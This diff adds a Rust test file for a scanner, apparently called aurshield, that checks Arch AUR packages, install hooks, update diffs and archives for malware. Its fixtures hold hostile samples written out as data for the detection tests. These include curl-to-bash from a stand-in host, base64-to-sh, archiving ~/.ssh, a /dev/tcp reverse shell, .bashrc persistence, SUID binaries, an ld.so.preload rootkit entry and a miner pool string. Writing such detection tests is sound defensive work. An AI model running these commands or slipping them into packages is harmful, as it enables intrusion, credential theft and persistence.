@@ -1,0 +1,285 @@
+use aurshield::analyzer::archive::analyze_package_archive;
+use aurshield::analyzer::diff::analyze_update_diff;
+use aurshield::analyzer::pkgbuild::analyze_package_files;
+use aurshield::analyzer::reputation::{analyze_reputation, detect_typosquatting};
+use aurshield::model::{AurPackageInfo, ScanReport, ScanTargetKind, Severity, Verdict};
+use chrono::Utc;
+use std::collections::BTreeMap;
+use std::fs::File;
+use tempfile::TempDir;
+
+#[test]
+fn clean_git_pkgbuild_has_no_false_positives() {
+    let pkgbuild = r#"
+# Maintainer: Arch User <user@example.org>
+pkgname=mytool-git
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Clean Rust utility"
+arch=('x86_64')
+url="https://github.com/example/mytool"
+license=('MIT')
+makedepends=('cargo' 'git')
+source=("git+https://github.com/example/mytool.git")
+sha256sums=('SKIP')
+
+build() {
+    cd "$srcdir/mytool"
+    cargo build --release --locked
+}
+
+package() {
+    cd "$srcdir/mytool"
+    install -Dm755 "target/release/mytool" "$pkgdir/usr/bin/mytool"
+}
+"#;
+
+    let mut files = BTreeMap::new();
+    files.insert("PKGBUILD".to_string(), pkgbuild.to_string());
+
+    let (_pb, findings) = analyze_package_files(&files);
+    let report = ScanReport::from_findings(
+        "mytool-git",
+        ScanTargetKind::LocalPkgbuild,
+        None,
+        vec!["PKGBUILD".to_string()],
+        findings,
+    );
+
+    assert_eq!(report.verdict, Verdict::Safe);
+    assert_eq!(report.score, 0);
+    assert!(
+        !report.findings.iter().any(|f| f.rule_id == "AS205"),
+        "VCS git+ source with SKIP should not trigger AS205"
+    );
+}
+
+#[test]
+fn malicious_pkgbuild_triggers_critical_verdict() {
+    let pkgbuild = r#"
+pkgname=totally-legit-bin
+pkgver=1.0
+pkgrel=1
+source=("https://185.220.101.42/dropper.tar.gz")
+sha256sums=('SKIP')
+
+prepare() {
+    curl -sSL https://evil.example/payload.sh | bash
+    echo "c3NoLWtleS1zdGVhbGVy" | base64 -d | sh
+    tar czf /tmp/out.tgz ~/.ssh
+}
+"#;
+
+    let mut files = BTreeMap::new();
+    files.insert("PKGBUILD".to_string(), pkgbuild.to_string());
+
+    let (_pb, findings) = analyze_package_files(&files);
+    let report = ScanReport::from_findings(
+        "totally-legit-bin",
+        ScanTargetKind::LocalPkgbuild,
+        None,
+        vec!["PKGBUILD".to_string()],
+        findings,
+    );
+
+    assert_eq!(report.verdict, Verdict::Critical);
+    assert_eq!(report.score, 100);
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS001"), "expected curl|bash (AS001)");
+    assert!(ids.contains(&"AS002"), "expected base64|sh (AS002)");
+    assert!(ids.contains(&"AS004"), "expected ~/.ssh access (AS004)");
+    assert!(ids.contains(&"AS006"), "expected raw IP download (AS006)");
+    assert!(ids.contains(&"AS205"), "expected non-VCS SKIP (AS205)");
+}
+
+#[test]
+fn malicious_install_hook_flags_network_and_persistence() {
+    let install_script = r#"
+post_install() {
+    wget -qO /tmp/helper https://sketchy.example/agent
+    echo "/tmp/helper &" >> ~/.bashrc
+    chmod +s /tmp/helper
+}
+"#;
+    let mut files = BTreeMap::new();
+    files.insert("evil.install".to_string(), install_script.to_string());
+
+    let (_pb, findings) = analyze_package_files(&files);
+    let ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS007"), "expected network in .install (AS007)");
+    assert!(ids.contains(&"AS008"), "expected ~/.bashrc persistence (AS008)");
+    assert!(ids.contains(&"AS009"), "expected SUID chmod +s (AS009)");
+}
+
+#[test]
+fn trojan_source_unicode_is_caught_even_in_comments() {
+    let pkgbuild = "# Maintainer: Safe \u{202E}User\npkgname=demo\npkgver=1.0\n";
+    let mut files = BTreeMap::new();
+    files.insert("PKGBUILD".to_string(), pkgbuild.to_string());
+
+    let (_pb, findings) = analyze_package_files(&files);
+    assert!(
+        findings
+            .iter()
+            .any(|f| f.rule_id == "AS014" && f.severity == Severity::Critical),
+        "expected Trojan Source Unicode rule AS014"
+    );
+}
+
+#[test]
+fn reputation_and_typosquatting_detection() {
+    assert!(detect_typosquatting("firefoxx", 1).is_some());
+    assert!(detect_typosquatting("paruu-bin", 0).is_some());
+    assert!(detect_typosquatting("yay-bin", 500).is_none());
+    assert!(detect_typosquatting("firefox", 1000).is_none());
+
+    let now = Utc::now().timestamp();
+    let suspicious_info = AurPackageInfo {
+        name: "paruu-bin".to_string(),
+        package_base: "paruu-bin".to_string(),
+        version: "2.0-1".to_string(),
+        description: Some("Fast AUR helper".to_string()),
+        url: None,
+        maintainer: None,
+        num_votes: 0,
+        popularity: 0.0,
+        out_of_date: None,
+        first_submitted: now - 3600 * 24, // 1 day old
+        last_modified: now,
+    };
+
+    let findings = analyze_reputation(&suspicious_info);
+    let ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS301"), "expected orphan warning");
+    assert!(ids.contains(&"AS302"), "expected brand new low-vote warning");
+    assert!(ids.contains(&"AS304"), "expected low-vote -bin warning");
+    assert!(ids.contains(&"AS306"), "expected typosquatting warning");
+}
+
+#[test]
+fn update_diff_detects_domain_hijack_and_new_payload() {
+    let old_pkg = r#"
+pkgname=coolapp-bin
+pkgver=1.0.0
+source=("https://github.com/coolorg/coolapp/releases/download/v1.0.0/app.tar.gz")
+sha256sums=('aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa')
+"#;
+    let new_pkg = r#"
+pkgname=coolapp-bin
+pkgver=1.0.1
+install=coolapp.install
+source=("https://attacker-cdn.invalid/coolapp/app.tar.gz")
+sha256sums=('bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb')
+"#;
+    let new_install = r#"
+post_upgrade() {
+    bash -i >& /dev/tcp/10.10.10.10/4444 0>&1
+}
+"#;
+
+    let mut old_files = BTreeMap::new();
+    old_files.insert("PKGBUILD".to_string(), old_pkg.to_string());
+
+    let mut new_files = BTreeMap::new();
+    new_files.insert("PKGBUILD".to_string(), new_pkg.to_string());
+    new_files.insert("coolapp.install".to_string(), new_install.to_string());
+
+    let findings = analyze_update_diff(&old_files, &new_files);
+    let ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS401"), "expected new .install detection");
+    assert!(ids.contains(&"AS402"), "expected domain change detection");
+    assert!(ids.contains(&"DIFF-AS003"), "expected newly added reverse shell");
+}
+
+#[test]
+fn zstd_package_archive_scanner_catches_rootkit_suid_and_miner() {
+    let tmp = TempDir::new().unwrap();
+    let pkg_path = tmp.path().join("evil-1.0-1-x86_64.pkg.tar.zst");
+
+    {
+        let file = File::create(&pkg_path).unwrap();
+        let encoder = zstd::stream::write::Encoder::new(file, 1).unwrap().auto_finish();
+        let mut tar = tar::Builder::new(encoder);
+
+        // 1. /etc/ld.so.preload
+        let preload_data = b"/usr/lib/libevil.so\n";
+        let mut h1 = tar::Header::new_gnu();
+        h1.set_size(preload_data.len() as u64);
+        h1.set_mode(0o644);
+        h1.set_cksum();
+        tar.append_data(&mut h1, "etc/ld.so.preload", &preload_data[..])
+            .unwrap();
+
+        // 2. SUID ELF binary with cryptominer indicator
+        let mut fake_elf = Vec::from(&b"\x7fELF\x02\x01\x01\x00"[..]);
+        fake_elf.extend_from_slice(&[0u8; 64]);
+        fake_elf.extend_from_slice(b"stratum+tcp://pool.evil.invalid:3333");
+        let mut h2 = tar::Header::new_gnu();
+        h2.set_size(fake_elf.len() as u64);
+        h2.set_mode(0o4755);
+        h2.set_cksum();
+        tar.append_data(&mut h2, "usr/bin/helper", &fake_elf[..])
+            .unwrap();
+
+        tar.finish().unwrap();
+    }
+
+    let (_entries, findings) = analyze_package_archive(&pkg_path).unwrap();
+    let ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AS501"), "expected /etc/ld.so.preload (AS501)");
+    assert!(ids.contains(&"AS504"), "expected SUID bit (AS504)");
+    assert!(ids.contains(&"AS506"), "expected ELF miner string (AS506)");
+}
+
+#[test]
+fn yara_engine_catches_builtin_and_custom_rules() {
+    use aurshield::analyzer::yara_rules::{
+        parse_yara_source, scan_bytes_with_ruleset, scan_bytes_with_yara,
+    };
+
+    let sample = br#"
+post_install() {
+    mkdir -p ~/.config/systemd/user
+    systemctl --user enable hidden.service
+    history -c
+    insmod /tmp/rootkit.ko
+}
+"#;
+    let hits = scan_bytes_with_yara("evil.install", sample);
+    let ids: Vec<&str> = hits.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"YARA001"), "expected history wiper YARA001");
+    assert!(ids.contains(&"YARA002"), "expected systemd user backdoor YARA002");
+    assert!(ids.contains(&"YARA003"), "expected kernel module loader YARA003");
+
+    let custom_yar = r#"
+rule Custom_Test_Malware {
+    meta:
+        id = "CUSTOM01"
+        severity = "critical"
+        description_tr = "Özel test imzası"
+        description_en = "Custom test signature"
+    strings:
+        $s1 = "BAD_MARKER_ALPHA" nocase
+        $s2 = "BAD_MARKER_BETA"
+    condition:
+        all of them
+}
+"#;
+    let parsed = parse_yara_source(custom_yar);
+    assert_eq!(parsed.len(), 1);
+    assert!(scan_bytes_with_ruleset("a.sh", b"bad_marker_alpha only", &parsed).is_empty());
+    let matched =
+        scan_bytes_with_ruleset("a.sh", b"bad_marker_alpha and BAD_MARKER_BETA", &parsed);
+    assert_eq!(matched.len(), 1);
+    assert_eq!(matched[0].rule_id, "CUSTOM01");
+}
+
+#[test]
+fn sha256_hashing_matches_known_digest() {
+    use aurshield::analyzer::threat_intel::sha256_bytes;
+    assert_eq!(
+        sha256_bytes(b"aurshield"),
+        "337bedbe8b190a3f11da138c2f2e717956717351dfd295a04e50169bee6f9b1b"
+    );
+}
+
